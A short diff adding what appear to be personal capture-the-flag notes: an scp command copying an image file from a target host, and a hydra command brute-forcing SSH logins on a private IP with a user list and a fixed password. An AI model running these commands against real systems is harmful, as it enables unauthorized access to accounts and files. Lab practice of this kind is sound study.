@@ -1,0 +1,6 @@
+File Download for your System
+sudo scp james@<target ip>:Alien_autospy.jpg
+
+
+ssh brutforce
+	>hydra -L user.txt -p '!d0ntKn0wmYp@ssw0rd' ssh://10.10.110.192 -vV
